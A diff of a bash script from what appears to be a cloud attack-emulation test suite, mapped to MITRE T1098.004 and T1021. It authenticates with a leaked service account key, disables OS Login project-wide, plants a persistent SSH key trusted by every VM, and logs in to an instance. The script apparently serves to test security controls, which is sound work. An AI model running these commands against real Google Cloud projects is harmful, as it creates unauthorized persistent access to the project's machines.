@@ -1,49 +1,39 @@
 #!/usr/bin/env bash
 source "$(dirname "$0")/common.sh"
 
-# ssh-keygen is called directly below (host-side key generation).
+# Scenario 2a (default project) — T1098.004 Account Manipulation: SSH
+# Authorized Keys. With the leaked key from scenario 1, the attacker turns
+# OS Login off and plants a project-wide SSH key that every VM trusts.
+
+# ssh-keygen runs locally (host-side key generation) in both modes.
 require_cmd ssh-keygen
 
 PROJECT_ID="${PROJECT_DEFAULT:-mitre-default}"
-PROJECT_NUMBER=$(get_project_number "${PROJECT_ID}")
+export MITRE_TECHNIQUE="T1098.004"
 run_gcloud config set project "$PROJECT_ID"
 
-# authenticate
-run_gcloud auth activate-service-account --key-file key.json
+expect_allowed "authenticate with leaked service account key" \
+    run_gcloud auth activate-service-account --key-file key.json
 
-# Use local directory for SSH keys to avoid Seatbelt issues
+# Use a local directory for SSH keys to avoid sandbox issues
 mkdir -p .ssh_keys
 SSH_KEY_PATH=".ssh_keys/persistence"
-
-# do ssh keys
-#ssh-keygen -t rsa -f $SSH_KEY_PATH -C persistence-user -q -N ""
-#chmod 400 $SSH_KEY_PATH
-#SSH_PUB_KEY=$(cat ${SSH_KEY_PATH}.pub)
 rm -f "$SSH_KEY_PATH" "${SSH_KEY_PATH}.pub"
-
-# Generate the key quietly without prompting
 ssh-keygen -t rsa -f "$SSH_KEY_PATH" -C "persistence-user" -q -N ""
-
 chmod 400 "$SSH_KEY_PATH"
 SSH_PUB_KEY=$(cat "${SSH_KEY_PATH}.pub")
+printf 'persistence-user:%s\n' "$SSH_PUB_KEY" > persistence-ssh-metadata-config
 
-cat > persistence-ssh-metadata-config << EOF
-persistence-user:$SSH_PUB_KEY
-EOF
-
-run_gcloud compute project-info add-metadata \
-    --metadata="enable-oslogin=FALSE"
-
-run_gcloud compute project-info add-metadata \
-    --metadata-from-file ssh-keys=persistence-ssh-metadata-config
+expect_allowed "disable OS Login project-wide" \
+    run_gcloud compute project-info add-metadata --metadata="enable-oslogin=FALSE"
+expect_allowed "add project-wide SSH key" \
+    run_gcloud compute project-info add-metadata --metadata-from-file ssh-keys=persistence-ssh-metadata-config
 
 FIRST_IP=$(run_gcloud compute instances list \
     --format="value(networkInterfaces[0].accessConfigs[0].natIP)" | head -1)
 
-VM_NAME=$(run_gcloud compute instances list \
-    --format="value(name)" | head -1)
+export MITRE_TECHNIQUE="T1021"
+expect_allowed "SSH to ${FIRST_IP} with the planted key" \
+    run_cmd ssh -o BatchMode=yes -o ConnectTimeout=10 -i "$SSH_KEY_PATH" -l persistence-user "${FIRST_IP}" true
 
-run_gcloud compute ssh persistence-user@"${VM_NAME}" \
-    --zone us-central1-a -- -vvvv
-
-ssh -vvvv -i "$SSH_KEY_PATH" -l persistence-user "${FIRST_IP}"
+finish_controls
